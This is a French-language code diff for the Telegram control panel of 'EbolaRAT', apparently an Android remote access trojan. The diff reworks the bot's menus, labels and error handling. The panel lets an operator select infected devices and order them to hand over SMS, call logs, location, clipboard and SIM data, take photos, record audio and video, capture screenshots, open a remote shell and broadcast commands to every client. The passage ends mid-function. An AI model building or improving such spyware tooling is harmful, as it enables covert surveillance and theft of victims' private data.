@@ -78,6 +78,51 @@ CLIENT_COMMANDS = {
     "shell_quit": "exit",
 }
 
+ACTION_LABELS = {
+    "deviceinfo": "Informations de l'appareil",
+    "getip": "Adresse IP",
+    "getmacaddress": "Adresse MAC",
+    "getsimdetails": "Détails de la carte SIM",
+    "getclipdata": "Presse-papiers",
+    "camlist": "Liste des caméras",
+    "getlocation": "Localisation",
+    "getlocation-result": "Localisation",
+    "getsms": "SMS",
+    "getsms-data": "Liste des SMS",
+    "getcalllogs": "Journal d'appels",
+    "getcalllogs-data": "Journal d'appels",
+    "startaudio": "Audio",
+    "stopaudio": "Audio",
+    "audio": "Audio",
+    "stopaudio-data": "Audio",
+    "startvideo": "Vidéo",
+    "stopvideo": "Vidéo",
+    "video": "Vidéo",
+    "stopvideo-data": "Vidéo",
+    "takepic": "Photo",
+    "takepic-image": "Photo",
+    "screenshot": "Capture d'écran",
+    "screencap": "Capture d'écran",
+    "screenshot-image": "Capture d'écran",
+    "shell": "Shell",
+    "shell-result": "Shell",
+    "vibrate": "Vibration",
+    "error": "Erreur",
+    "bye": "Déconnexion",
+    "hello": "Connexion",
+    "hello-ack": "Connexion",
+    "file": "Fichier",
+    "file-chunk": "Fichier",
+}
+
+KIND_LABELS = {
+    "image": "Photo",
+    "screenshot": "Capture d'écran",
+    "audio": "Audio",
+    "video": "Vidéo",
+    "file": "Fichier",
+}
+
 
 # ===========================================================================
 # Configuration
@@ -375,110 +420,146 @@ class EbolaBot:
 
     async def reply(self, message, text, keyboard=None):
         try:
-            await self._retry_call(
+            return await self._retry_call(
                 lambda: message.reply_text(
                     text=text, reply_markup=keyboard,
                     disable_web_page_preview=True))
         except Exception as e:
             LOG.warning("reply_text: %s", e)
+            return None
+
+    async def edit_text_by_id(self, chat_id, message_id, text, keyboard=None):
+        try:
+            await self._retry_call(
+                lambda: self.app.bot.edit_message_text(
+                    chat_id=chat_id, message_id=message_id, text=text,
+                    reply_markup=keyboard, disable_web_page_preview=True))
+            return True
+        except BadRequest as e:
+            if "not modified" not in str(e).lower():
+                LOG.debug("edit_message_text: %s", e)
+            return True
+        except Exception as e:
+            LOG.warning("edit_message_text: %s", e)
+            return False
 
     # --- menus --------------------------------------------------------------
     def kb_main(self):
         return InlineKeyboardMarkup([
-            [InlineKeyboardButton("📱 Clients", callback_data="menu:sessions"),
-             InlineKeyboardButton("⚙️ Commandes", callback_data="menu:cmds")],
-            [InlineKeyboardButton("📡 Serveur", callback_data="menu:server"),
-             InlineKeyboardButton("🔄 Statut", callback_data="menu:status")],
-            [InlineKeyboardButton("📜 Logs actif", callback_data="menu:logs")],
+            [InlineKeyboardButton("Clients", callback_data="menu:sessions"),
+             InlineKeyboardButton("Commandes", callback_data="menu:cmds")],
+            [InlineKeyboardButton("Serveur", callback_data="menu:server"),
+             InlineKeyboardButton("Statut", callback_data="menu:status")],
+            [InlineKeyboardButton("Journal du client actif", callback_data="menu:logs")],
         ])
 
-    def kb_back(self, target="menu:main"):
-        return InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Menu", callback_data=target)]])
+    def kb_back(self, target="menu:main", label="Retour"):
+        return InlineKeyboardMarkup([[InlineKeyboardButton(label, callback_data=target)]])
 
     def kb_sessions(self):
         rows = []
         for s in self.control.sessions():
             label = s["label"] or s["model"] or (s["client_id"] or "?")[:8]
-            mark = "✅" if s["is_active"] else ("🟢" if s["alive"] else "⚪")
-            text = f"{mark} #{s['index']} {label} — {s['model']}"
-            rows.append([InlineKeyboardButton(text, callback_data=f"use:{s['session_id'][:8]}")])
-        rows.append([InlineKeyboardButton("🔄 Rafraîchir", callback_data="menu:sessions")])
-        rows.append([InlineKeyboardButton("⬅️ Menu", callback_data="menu:main")])
+            prefix = "[actif] " if s["is_active"] else ""
+            suffix = "" if s["alive"] else " (hors ligne)"
+            rows.append([InlineKeyboardButton(
+                f"{prefix}#{s['index']} {label}{suffix}",
+                callback_data=f"use:{s['session_id'][:8]}")])
+        rows.append([InlineKeyboardButton("Actualiser", callback_data="menu:sessions")])
+        rows.append([InlineKeyboardButton("Menu principal", callback_data="menu:main")])
         return InlineKeyboardMarkup(rows)
 
     def active_header(self):
         active = self.control.active_session()
         if active is None:
-            return "Aucun client actif. Choisis-en un dans 📱 Clients."
+            return "Aucun client sélectionné. Ouvrez Clients pour en choisir un."
         return f"Client actif : {self.control.describe(active)}"
 
     def kb_commands(self):
-        return InlineKeyboardMarkup([
-            [InlineKeyboardButton("ℹ️ Infos", callback_data="menu:info"),
-             InlineKeyboardButton("📍 Localisation", callback_data="cmd:loc")],
-            [InlineKeyboardButton("✉️ SMS", callback_data="menu:comms"),
-             InlineKeyboardButton("📞 Appels", callback_data="cmd:calllogs"),
-             InlineKeyboardButton("📋 Presse-papiers", callback_data="cmd:getclip")],
-            [InlineKeyboardButton("🖼️ Screenshot", callback_data="cmd:screenshot"),
-             InlineKeyboardButton("📸 Photo", callback_data="prompt:takepic"),
-             InlineKeyboardButton("🎥 Vidéo", callback_data="menu:video")],
-            [InlineKeyboardButton("🎤 Audio", callback_data="menu:audio"),
-             InlineKeyboardButton("📳 Vibrate", callback_data="prompt:vibrate"),
-             InlineKeyboardButton("🐚 Shell", callback_data="cmd:shell")],
-            [InlineKeyboardButton("⚙️ Commande libre", callback_data="prompt:raw")],
-            [InlineKeyboardButton("❌ Déconnecter ce client", callback_data="confirm:bye")],
-            [InlineKeyboardButton("⬅️ Menu", callback_data="menu:main")],
-        ])
+        rows = [
+            [InlineKeyboardButton("Informations", callback_data="menu:info"),
+             InlineKeyboardButton("Messages et appels", callback_data="menu:comms")],
+            [InlineKeyboardButton("Localisation", callback_data="cmd:loc"),
+             InlineKeyboardButton("Capture d'écran", callback_data="cmd:screenshot")],
+            [InlineKeyboardButton("Photo", callback_data="menu:photo"),
+             InlineKeyboardButton("Vidéo", callback_data="menu:video"),
+             InlineKeyboardButton("Audio", callback_data="menu:audio")],
+            [InlineKeyboardButton("Presse-papiers", callback_data="cmd:getclip"),
+             InlineKeyboardButton("Vibration", callback_data="prompt:vibrate"),
+             InlineKeyboardButton("Shell", callback_data="cmd:shell")],
+            [InlineKeyboardButton("Commande libre", callback_data="prompt:raw")],
+        ]
+        if self.shell_session_id:
+            rows.append([InlineKeyboardButton("Quitter le shell", callback_data="cmd:shell_quit")])
+        rows.append([InlineKeyboardButton("Déconnecter ce client", callback_data="confirm:bye")])
+        rows.append([InlineKeyboardButton("Menu principal", callback_data="menu:main")])
+        return InlineKeyboardMarkup(rows)
 
     def kb_info(self):
         return InlineKeyboardMarkup([
-            [InlineKeyboardButton("📱 deviceInfo", callback_data="cmd:devinfo"),
-             InlineKeyboardButton("🌐 getIP", callback_data="cmd:getip")],
-            [InlineKeyboardButton("🔗 getMAC", callback_data="cmd:getmac"),
-             InlineKeyboardButton("📶 getSimDetails", callback_data="cmd:getsim")],
-            [InlineKeyboardButton("📋 getClipData", callback_data="cmd:getclip"),
-             InlineKeyboardButton("📷 camList", callback_data="cmd:camlist")],
-            [InlineKeyboardButton("⬅️ Commandes", callback_data="menu:cmds")],
+            [InlineKeyboardButton("Informations de l'appareil", callback_data="cmd:devinfo"),
+             InlineKeyboardButton("Adresse IP", callback_data="cmd:getip")],
+            [InlineKeyboardButton("Adresse MAC", callback_data="cmd:getmac"),
+             InlineKeyboardButton("Détails de la carte SIM", callback_data="cmd:getsim")],
+            [InlineKeyboardButton("Presse-papiers", callback_data="cmd:getclip"),
+             InlineKeyboardButton("Lister les caméras", callback_data="cmd:camlist")],
+            [InlineKeyboardButton("Retour aux commandes", callback_data="menu:cmds")],
         ])
 
     def kb_comms(self):
         return InlineKeyboardMarkup([
-            [InlineKeyboardButton("✉️ SMS reçus", callback_data="cmd:sms_in"),
-             InlineKeyboardButton("📤 SMS envoyés", callback_data="cmd:sms_sent")],
-            [InlineKeyboardButton("📞 Journal d'appels", callback_data="cmd:calllogs"),
-             InlineKeyboardButton("📍 Position", callback_data="cmd:loc")],
-            [InlineKeyboardButton("⬅️ Commandes", callback_data="menu:cmds")],
+            [InlineKeyboardButton("SMS reçus", callback_data="cmd:sms_in"),
+             InlineKeyboardButton("SMS envoyés", callback_data="cmd:sms_sent")],
+            [InlineKeyboardButton("Journal d'appels", callback_data="cmd:calllogs"),
+             InlineKeyboardButton("Position", callback_data="cmd:loc")],
+            [InlineKeyboardButton("Retour aux commandes", callback_data="menu:cmds")],
         ])
 
     def kb_audio(self):
         return InlineKeyboardMarkup([
-            [InlineKeyboardButton("▶️ Démarrer audio", callback_data="cmd:startaudio"),
-             InlineKeyboardButton("⏹️ Arrêter audio", callback_data="cmd:stopaudio")],
-            [InlineKeyboardButton("⬅️ Commandes", callback_data="menu:cmds")],
+            [InlineKeyboardButton("Démarrer l'audio", callback_data="cmd:startaudio"),
+             InlineKeyboardButton("Arrêter l'audio", callback_data="cmd:stopaudio")],
+            [InlineKeyboardButton("Retour aux commandes", callback_data="menu:cmds")],
+        ])
+
+    def kb_photo(self):
+        return InlineKeyboardMarkup([
+            [InlineKeyboardButton("Caméra 0", callback_data="takepic:0"),
+             InlineKeyboardButton("Caméra 1", callback_data="takepic:1"),
+             InlineKeyboardButton("Caméra 2", callback_data="takepic:2")],
+            [InlineKeyboardButton("Autre numéro", callback_data="prompt:takepic"),
+             InlineKeyboardButton("Lister les caméras", callback_data="cmd:camlist")],
+            [InlineKeyboardButton("Retour aux commandes", callback_data="menu:cmds")],
         ])
 
     def kb_video(self):
         return InlineKeyboardMarkup([
-            [InlineKeyboardButton("▶️ Démarrer vidéo", callback_data="prompt:startvideo"),
-             InlineKeyboardButton("⏹️ Arrêter vidéo", callback_data="cmd:stopvideo")],
-            [InlineKeyboardButton("⬅️ Commandes", callback_data="menu:cmds")],
+            [InlineKeyboardButton("Caméra 0", callback_data="startvid:0"),
+             InlineKeyboardButton("Caméra 1", callback_data="startvid:1"),
+             InlineKeyboardButton("Caméra 2", callback_data="startvid:2")],
+            [InlineKeyboardButton("Autre numéro", callback_data="prompt:startvideo"),
+             InlineKeyboardButton("Arrêter la vidéo", callback_data="cmd:stopvideo")],
+            [InlineKeyboardButton("Lister les caméras", callback_data="cmd:camlist"),
+             InlineKeyboardButton("Retour aux commandes", callback_data="menu:cmds")],
         ])
 
     def kb_shell(self):
         return InlineKeyboardMarkup([
-            [InlineKeyboardButton("⏹️ Quitter le shell", callback_data="cmd:shell_quit")],
+            [InlineKeyboardButton("Quitter le shell", callback_data="cmd:shell_quit")],
         ])
 
-    def kb_confirm(self, yes_data, no_data="menu:main"):
+    def kb_confirm(self, yes_data, no_data="menu:main",
+                   yes_label="Oui", no_label="Non"):
         return InlineKeyboardMarkup([
-            [InlineKeyboardButton("✅ Oui", callback_data=yes_data),
-             InlineKeyboardButton("❌ Non", callback_data=no_data)],
+            [InlineKeyboardButton(yes_label, callback_data=yes_data),
+             InlineKeyboardButton(no_label, callback_data=no_data)],
         ])
 
     def server_status_text(self):
         st = self.control.status()
         lines = []
-        lines.append("📡 Serveur : " + ("🟢 Démarré" if st["running"] else "🔴 Arrêté"))
+        lines.append("Panneau du serveur")
+        lines.append("Serveur : " + ("démarré" if st["running"] else "arrêté"))
         lines.append(f"Écoute : {st['host']}:{st['port']}")
         lines.append(f"Clients connectés : {st['session_count']}")
         active = st.get("active")
@@ -495,28 +576,65 @@ class EbolaBot:
         running = self.control.running
         rows = []
         if running:
-            rows.append([InlineKeyboardButton("⏹️ Arrêter le serveur", callback_data="confirm:srv_stop"),
-                         InlineKeyboardButton("🔄 Redémarrer", callback_data="confirm:srv_restart")])
+            rows.append([InlineKeyboardButton("Arrêter le serveur", callback_data="confirm:srv_stop"),
+                         InlineKeyboardButton("Redémarrer le serveur", callback_data="confirm:srv_restart")])
         else:
-            rows.append([InlineKeyboardButton("▶️ Démarrer le serveur", callback_data="srv:start"),
-                         InlineKeyboardButton("🔄 Statut", callback_data="menu:status")])
-        rows.append([InlineKeyboardButton("📋 Sessions", callback_data="menu:sessions"),
-                     InlineKeyboardButton("📢 Broadcast", callback_data="prompt:broadcast")])
-        rows.append([InlineKeyboardButton("🏷️ Label actif", callback_data="prompt:label_active"),
-                     InlineKeyboardButton("🏷️ Unlabel", callback_data="prompt:unlabel")])
-        rows.append([InlineKeyboardButton("📜 Logs actif", callback_data="menu:logs"),
-                     InlineKeyboardButton("❌ Bye client", callback_data="prompt:bye_ref")])
-        rows.append([InlineKeyboardButton("⬅️ Menu", callback_data="menu:main")])
+            rows.append([InlineKeyboardButton("Démarrer le serveur", callback_data="srv:start"),
+                         InlineKeyboardButton("Actualiser", callback_data="menu:server")])
+        rows.append([InlineKeyboardButton("Clients", callback_data="menu:sessions"),
+                     InlineKeyboardButton("Diffuser une commande", callback_data="prompt:broadcast")])
+        rows.append([InlineKeyboardButton("Nommer le client actif", callback_data="prompt:label_active"),
+                     InlineKeyboardButton("Supprimer un nom", callback_data="prompt:unlabel")])
+        rows.append([InlineKeyboardButton("Journal du client actif", callback_data="menu:logs"),
+                     InlineKeyboardButton("Déconnecter un client", callback_data="prompt:bye_ref")])
+        rows.append([InlineKeyboardButton("Menu principal", callback_data="menu:main")])
         return InlineKeyboardMarkup(rows)
+
+    @staticmethod
+    def describe_command(command):
+        cmd = (command or "").strip()
+        low = cmd.lower()
+        if low.startswith("takepic "):
+            return f"Photo (caméra {cmd.split(None, 1)[1]})"
+        if low.startswith("startvideo "):
+            return f"Démarrage vidéo (caméra {cmd.split(None, 1)[1]})"
+        if low.startswith("vibrate "):
+            return f"Vibration ({cmd.split(None, 1)[1]} fois)"
+        if low == "getsms inbox":
+            return "SMS reçus"
+        if low == "getsms sent":
+            return "SMS envoyés"
+        labels = {
+            "deviceinfo": "Informations de l'appareil",
+            "getip": "Adresse IP",
+            "getmacaddress": "Adresse MAC",
+            "getsimdetails": "Détails de la carte SIM",
+            "getclipdata": "Presse-papiers",
+            "camlist": "Liste des caméras",
+            "getlocation": "Localisation",
+            "getcalllogs": "Journal d'appels",
+            "screenshot": "Capture d'écran",
+            "screencap": "Capture d'écran",
+            "startaudio": "Démarrage de l'audio",
+            "stopaudio": "Arrêt de l'audio",
+            "stopvideo": "Arrêt de la vidéo",
+            "shell": "Mode shell",
+            "exit": "Quitter le shell",
+        }
+        return labels.get(low, cmd)
 
     # --- handlers commandes ------------------------------------------------
     async def cmd_start(self, update, context):
         if not self.is_admin(update):
             return
         self.register_chat(update)
-        await self.reply(update.message,
-                         "Bienvenue dans la télécommande EbolaRAT.\n\n" + self.server_status_text(),
-                         self.kb_main())
+        text = ("Bienvenue dans la télécommande EbolaRAT.\n\n"
+                "Utilisation :\n"
+                "1. Ouvrez Clients et sélectionnez l'appareil à piloter.\n"
+                "2. Ouvrez Commandes pour envoyer une action au client sélectionné.\n"
+                "3. Les réponses, photos, vidéos et audios arrivent automatiquement dans ce chat.\n\n"
+                + self.server_status_text())
+        await self.reply(update.message, text, self.kb_main())
 
     async def cmd_status(self, update, context):
         if not self.is_admin(update):
@@ -535,34 +653,111 @@ class EbolaBot:
             return
         self.register_chat(update)
         await self.reply(update.message,
-                         "Commandes : /start /status /sessions /help\n"
-                         "Utilise les boutons pour piloter le serveur et les clients. "
-                         "Un texte libre est envoyé au client actif (ou au shell si actif).",
+                         "Aide\n\n"
+                         "Commandes disponibles :\n"
+                         "/start - menu principal\n"
+                         "/status - état du serveur\n"
+                         "/sessions - liste des clients\n"
+                         "/help - cette aide\n\n"
+                         "Vous pouvez aussi écrire directement une commande : elle sera "
+                         "envoyée au client actif (ou au shell si le mode shell est actif).",
                          self.kb_main())
 
     async def cmd_unknown(self, update, context):
         if not self.is_admin(update):
             return
         self.register_chat(update)
-        await self.reply(update.message, "Commande inconnue. Utilise /start ou les boutons.",
+        await self.reply(update.message,
+                         "Commande inconnue. Utilisez /start pour ouvrir le menu.",
                          self.kb_main())
 
     def sessions_text(self):
+        if not self.control.running:
+            return "Clients\nLe serveur est arrêté. Ouvrez Serveur pour le démarrer."
         sessions = self.control.sessions()
         if not sessions:
-            state = "Serveur arrêté." if not self.control.running else "Aucun client connecté."
-            return f"📱 Clients\n{state}"
-        lines = ["📱 Clients connectés :"]
+            return "Clients\nAucun client connecté pour le moment."
+        lines = ["Clients connectés :"]
         for s in sessions:
             label = s["label"] or "-"
-            mark = "✅" if s["is_active"] else "▫️"
+            prefix = "[actif] " if s["is_active"] else ""
+            suffix = "" if s["alive"] else " (hors ligne)"
             lines.append(
-                f"{mark} #{s['index']} {label} | {s['model']} | "
-                f"{(s['client_id'] or '?')[:8]} | {s['state']}")
-        lines.append("Sélectionne un client ci-dessous.")
+                f"{prefix}#{s['index']} {label} | {s['model']} | "
+                f"{(s['client_id'] or '?')[:8]} | {s['state']}{suffix}")
+        lines.append("")
+        lines.append("Sélectionnez un client ci-dessous pour le piloter.")
         return "\n".join(lines)
 
     # --- texte libre / saisies en attente -----------------------------------
+    def friendly_error(self, res):
+        err = "" if res is None else str(res)
+        low = err.lower()
+        if ("aucun terminal actif" in low or "aucun client" in low
+                or "reference vide" in low):
+            return "Aucun client sélectionné. Ouvrez Clients pour en choisir un."
+        if "serveur arrete" in low or "serveur arrêté" in low:
+            return "Le serveur est arrêté. Ouvrez Serveur pour le démarrer."
+        return err
+
+    def error_keyboard(self, res):
+        low = ("" if res is None else str(res)).lower()
+        if ("aucun terminal actif" in low or "aucun client" in low
+                or "reference vide" in low):
+            return self.kb_back("menu:sessions", "Choisir un client")
+        if "serveur arrete" in low or "serveur arrêté" in low:
+            return self.kb_back("menu:server", "Ouvrir Serveur")
+        return None
+
+    def cancel_keyboard(self):
+        return InlineKeyboardMarkup([[InlineKeyboardButton("Annuler", callback_data="cancel")]])
+
+    def send_command_to_active(self, command):
+        """Envoie une commande au client actif, retourne (ok, texte, clavier)."""
+        if not self.control.running:
+            return (False, "Le serveur est arrêté. Ouvrez Serveur pour le démarrer.",
+                    self.kb_back("menu:server", "Ouvrir Serveur"))
+        if self.shell_session_id and command not in ("exit", "shell"):
+            return (False,
+                    "Le mode shell est actif. Quittez le shell avant d'envoyer une autre commande.",
+                    self.kb_shell())
+        ok, res = self.control.send(command)
+        if ok:
+            desc = self.control.describe(res)
+            label = self.describe_command(command)
+            text = f"Commande envoyée à {desc} : {label}."
+            kb = None
+            if command == "shell":
+                self.shell_session_id = res.session_id
+                text += ("\nLe mode shell est actif. Écrivez vos commandes en texte libre, "
+                         "puis utilisez Quitter le shell pour en sortir.")
+                kb = self.kb_shell()
+            elif command == "exit":
+                self.shell_session_id = None
+            return True, text, kb
+        err = self.friendly_error(res)
+        return False, f"Impossible d'envoyer la commande : {err}", self.error_keyboard(res)
+
+    async def execute_client_command(self, query, command):
+        """Commande lancee depuis un bouton de menu : reponse dans un nouveau
+        message, le menu reste ouvert pour enchainer les actions."""
+        ok, text, kb = self.send_command_to_active(command)
+        target = query.message
+        if target is not None:
+            await self.reply(target, text, kb)
+
+    async def finish_prompt(self, chat_id, prompt_msg_id, text, keyboard=None):
+        if prompt_msg_id:
+            edited = await self.edit_text_by_id(chat_id, prompt_msg_id, text, keyboard)
+            if edited:
+                return
+        try:
+            await self._retry_call(lambda: self.app.bot.send_message(
+                chat_id=chat_id, text=text, reply_markup=keyboard,
+                disable_web_page_preview=True))
+        except Exception as e:
+            LOG.warning("send_message prompt: %s", e)
+
     async def on_text(self, update, context):
         if not self.is_admin(update):
             return
@@ -576,119 +771,96 @@ class EbolaBot:
         key = (update.effective_chat.id, update.effective_user.id)
         pending = self.pending.pop(key, None)
         if pending:
-            action, extra = pending
-            await self.handle_pending(update, action, extra, text)
+            action, extra, prompt_chat_id, prompt_msg_id = pending
+            await self.handle_pending(update, action, extra, text,
+                                      prompt_chat_id, prompt_msg_id)
             return
-        # mode shell : tout texte part au client actif
+        # mode shell : tout texte part au client actif (resultat en evenement)
         if self.shell_session_id:
             active = self.control.active_session()
             if active and active.session_id == self.shell_session_id:
                 ok, res = self.control.send(text)
                 if not ok:
-                    await self.reply(message, f"❌ {res}")
-                    self.shell_session_id = None
+                    await self.reply(message, self.friendly_error(res), self.kb_shell())
                 return
             self.shell_session_id = None
-        # commande libre par defaut (comme le CLI)
         if not self.control.running:
-            await self.reply(message, "Le serveur est arrêté. Utilise /start pour le démarrer.",
-                             self.kb_main())
+            await self.reply(message,
+                             "Le serveur est arrêté. Ouvrez Serveur pour le démarrer.",
+                             self.kb_back("menu:server", "Ouvrir Serveur"))
             return
-        ok, res = self.control.send(text)
-        if ok:
-            await self.reply(message, f"📤 Envoyé à {self.control.describe(res)} : {text}",
-                             self.kb_commands())
-        else:
-            await self.reply(message, f"❌ {res}", self.kb_commands())
+        ok, msg, kb = self.send_command_to_active(text)
+        await self.reply(message, msg, kb)
 
-    async def handle_pending(self, update, action, extra, text):
-        message = update.message
+    async def handle_pending(self, update, action, extra, text,
+                             prompt_chat_id=None, prompt_msg_id=None):
+        chat_id = prompt_chat_id or update.effective_chat.id
+        key = (update.effective_chat.id, update.effective_user.id)
+
+        def keep_prompt(error_text):
+            self.pending[key] = (action, extra, chat_id, prompt_msg_id)
+
         if action == "vibrate":
             try:
                 n = int(text)
                 if not (1 <= n <= 10):
                     raise ValueError
             except ValueError:
-                await self.reply(message, "❌ Nombre attendu entre 1 et 10.", self.kb_commands())
+                keep_prompt(None)
+                await self.finish_prompt(
+                    chat_id, prompt_msg_id,
+                    "Nombre invalide. Envoyez un nombre entre 1 et 10.",
+                    self.cancel_keyboard())
                 return
-            await self.send_client_command(message, f"vibrate {n}")
+            ok, res, kb = self.send_command_to_active(f"vibrate {n}")
+            await self.finish_prompt(chat_id, prompt_msg_id, res, kb)
         elif action in ("takepic", "startvideo"):
             try:
                 cam = int(text)
                 if cam < 0:
                     raise ValueError
             except ValueError:
-                await self.reply(message, "❌ Identifiant caméra invalide (entier >= 0).",
-                                 self.kb_commands())
+                keep_prompt(None)
+                await self.finish_prompt(
+                    chat_id, prompt_msg_id,
+                    "Numéro de caméra invalide. Envoyez un nombre entier positif (exemple : 0).",
+                    self.cancel_keyboard())
                 return
             cmd = f"takepic {cam}" if action == "takepic" else f"startVideo {cam}"
-            await self.send_client_command(message, cmd)
+            ok, res, kb = self.send_command_to_active(cmd)
+            await self.finish_prompt(chat_id, prompt_msg_id, res, kb)
         elif action == "raw":
-            await self.send_client_command(message, text)
+            ok, res, kb = self.send_command_to_active(text)
+            await self.finish_prompt(chat_id, prompt_msg_id, res, kb)
         elif action == "broadcast":
             sent, total, msg = self.control.broadcast(text)
-            await self.reply(message, ("✅ " if sent else "⚠️ ") + msg, self.kb_server())
+            if total == 0:
+                out = "Aucun client connecté : commande non envoyée."
+            else:
+                out = f"Commande diffusée à {sent} client(s) sur {total}."
+            await self.finish_prompt(chat_id, prompt_msg_id, out)
         elif action in ("label_active", "label_sid"):
             ref = None if action == "label_active" else extra
             if ref is None:
                 active = self.control.active_session()
                 if active is None:
-                    await self.reply(message, "❌ Aucun client actif.", self.kb_server())
+                    await self.finish_prompt(chat_id, prompt_msg_id,
+                                             "Aucun client sélectionné.")
                     return
                 ref = active.session_id
             ok, res = self.control.label(ref, text)
-            if ok:
-                await self.reply(message, f"✅ {res}", self.kb_server())
-            else:
-                await self.reply(message, f"❌ {res}", self.kb_server())
+            out = res if ok else "Impossible de nommer le client : " + str(res)
+            await self.finish_prompt(chat_id, prompt_msg_id, out)
         elif action == "unlabel":
             ok, res = self.control.unlabel(text)
-            if ok:
-                await self.reply(message, f"✅ {res}", self.kb_server())
-            else:
-                await self.reply(message, f"❌ {res}", self.kb_server())
+            out = res if ok else "Impossible de supprimer ce nom : " + str(res)
+            await self.finish_prompt(chat_id, prompt_msg_id, out)
         elif action == "bye_ref":
             ok, res = self.control.disconnect(text)
-            if ok:
-                await self.reply(message, f"✅ {res}", self.kb_sessions())
-            else:
-                await self.reply(message, f"❌ {res}", self.kb_sessions())
+            out = res if ok else "Impossible de déconnecter ce client : " + self.friendly_error(res)
+            await self.finish_prompt(chat_id, prompt_msg_id, out)
         else:
-            await self.reply(message, "Action inconnue.", self.kb_main())
-
-    # --- envoi de commandes client -----------------------------------------
-    async def send_client_command(self, message_or_query, command, from_callback=False):
-        if self.shell_session_id and command not in ("exit", "shell"):
-            text = "🐚 Mode shell actif : quitte d'abord le shell avant d'envoyer une autre commande."
-            if from_callback:
-                await self.answer(message_or_query, text, self.kb_shell())
-            else:
-                await self.reply(message_or_query, text, self.kb_shell())
-            return False
-        ok, res = self.control.send(command)
-        if ok:
-            desc = self.control.describe(res)
-            text = f"📤 Envoyé à {desc} : {command}"
-            if command == "shell":
-                self.shell_session_id = res.session_id
-                text += "\n🐚 Mode shell actif : écris tes commandes en texte libre."
-                kb = self.kb_shell()
-            elif command == "exit":
-                self.shell_session_id = None
-                kb = self.kb_commands()
-            else:
-                kb = self.kb_commands()
-            if from_callback:
-                await self.answer(message_or_query, text, kb)
-            else:
-                await self.reply(message_or_query, text, kb)
-            return True
-        text = f"❌ {res}"
-        if from_callback:
-            await self.answer(message_or_query, text, self.kb_commands())
-        else:
-            await self.reply(message_or_query, text, self.kb_commands())
-        return False
+            await self.finish_prompt(chat_id, prompt_msg_id, "Action inconnue.")
 
     # --- callback boutons ---------------------------------------------------
     async def on_callback(self, update, context):
@@ -705,7 +877,7 @@ class EbolaBot:
             await self.handle_callback(query, data)
         except Exception:
             LOG.exception("Erreur callback %s", data)
-            await self.answer(query, "❌ Erreur interne, voir la console du bot.", self.kb_main())
+            await self.answer(query, "Erreur interne. Consultez la console du bot.", self.kb_main())
 
     async def handle_callback(self, query, data):
         # --- menus ---
@@ -720,27 +892,68 @@ class EbolaBot:
             await self.answer(query, self.sessions_text(), self.kb_sessions())
             return
         if data == "menu:cmds":
-            text = "⚙️ Commandes\n" + self.active_header()
             if not self.control.running:
-                text = "Le serveur est arrêté. Démarre-le depuis 📡 Serveur."
-            await self.answer(query, text, self.kb_commands())
+                await self.answer(
+                    query, "Le serveur est arrêté. Ouvrez Serveur pour le démarrer.",
+                    self.kb_back("menu:server", "Ouvrir Serveur"))
+                return
+            if self.control.active_session() is None:
+                await self.answer(
+                    query,
+                    "Aucun client sélectionné.\nOuvrez Clients pour choisir un appareil.",
+                    self.kb_sessions())
+                return
+            await self.answer(
+                query,
+                "Commandes\n" + self.active_header()
+                + "\n\nChoisissez une action ci-dessous. Les réponses arrivent "
+                  "automatiquement dans ce chat.",
+                self.kb_commands())
             return
-        if data == "menu:info":
-            await self.answer(query, "ℹ️ Infos\n" + self.active_header(), self.kb_info())
-            return
-        if data == "menu:comms":
-            await self.answer(query, "✉️ Messages / appels\n" + self.active_header(), self.kb_comms())
-            return
-        if data == "menu:audio":
-            await self.answer(query, "🎤 Audio\n" + self.active_header(), self.kb_audio())
-            return
-        if data == "menu:video":
-            await self.answer(query, "🎥 Vidéo\n" + self.active_header(), self.kb_video())
+        if data in ("menu:info", "menu:comms", "menu:audio", "menu:video", "menu:photo"):
+            if self.control.active_session() is None:
+                await self.answer(
+                    query,
+                    "Aucun client sélectionné.\nOuvrez Clients pour choisir un appareil.",
+                    self.kb_sessions())
+                return
+            header = self.active_header()
+            if data == "menu:info":
+                text = ("Informations\n" + header
+                        + "\n\nChoisissez une information à demander.")
+                kb = self.kb_info()
+            elif data == "menu:comms":
+                text = ("Messages et appels\n" + header
+                        + "\n\nChoisissez ce que vous voulez consulter.")
+                kb = self.kb_comms()
+            elif data == "menu:audio":
+                text = ("Audio\n" + header
+                        + "\n\nDémarrez l'enregistrement, puis arrêtez-le pour "
+                          "recevoir le fichier audio.")
+                kb = self.kb_audio()
+            elif data == "menu:video":
+                text = ("Vidéo\n" + header
+                        + "\n\nChoisissez une caméra pour démarrer l'enregistrement, "
+                          "puis utilisez Arrêter la vidéo pour recevoir le fichier.")
+                kb = self.kb_video()
+            else:
+                text = ("Photo\n" + header
+                        + "\n\nChoisissez la caméra à utiliser. La caméra 0 est "
+                          "généralement l'arrière et la 1 l'avant ; utilisez "
+                          "Lister les caméras en cas de doute.")
+                kb = self.kb_photo()
+            await self.answer(query, text, kb)
             return
         if data == "menu:logs":
+            if self.control.active_session() is None:
+                await self.answer(
+                    query,
+                    "Aucun client sélectionné.\nOuvrez Clients pour choisir un appareil.",
+                    self.kb_sessions())
+                return
             ok, res = self.control.logs(None)
-            text = res if ok else f"❌ {res}"
-            await self.answer(query, "📜 Logs du client actif\n" + text[:3500], self.kb_main())
+            text = res if ok else "Impossible de lire le journal : " + self.friendly_error(res)
+            await self.answer(query, "Journal du client actif\n\n" + text[:3500], self.kb_main())
             return
         if data == "menu:server":
             await self.answer(query, self.server_status_text(), self.kb_server())
@@ -752,95 +965,147 @@ class EbolaBot:
             ok, res = self.control.select(sid)
             if ok:
                 self.shell_session_id = None
-                await self.answer(query,
-                                  f"✅ Client actif : {self.control.describe(res)}\n\n⚙️ Commandes",
-                                  self.kb_commands())
+                await self.answer(
+                    query,
+                    "Client actif : " + self.control.describe(res)
+                    + "\n\nCommandes\nChoisissez une action ci-dessous. Les réponses "
+                      "arrivent automatiquement dans ce chat.",
+                    self.kb_commands())
             else:
-                await self.answer(query, f"❌ {res}", self.kb_sessions())
+                await self.answer(query, "Impossible de sélectionner ce client : "
+                                  + self.friendly_error(res), self.kb_sessions())
             return
 
-        # --- commandes sans argument ---
+        # --- commandes directes depuis un bouton ---
         if data.startswith("cmd:"):
             key = data.split(":", 1)[1]
             cmd = CLIENT_COMMANDS.get(key)
             if not cmd:
                 await self.answer(query, "Commande inconnue.", self.kb_commands())
                 return
-            await self.send_client_command(query, cmd, from_callback=True)
+            if key == "shell_quit":
+                ok, text, kb = self.send_command_to_active(cmd)
+                await self.answer(query, text)
+                return
+            await self.execute_client_command(query, cmd)
+            return
+        if data.startswith("takepic:"):
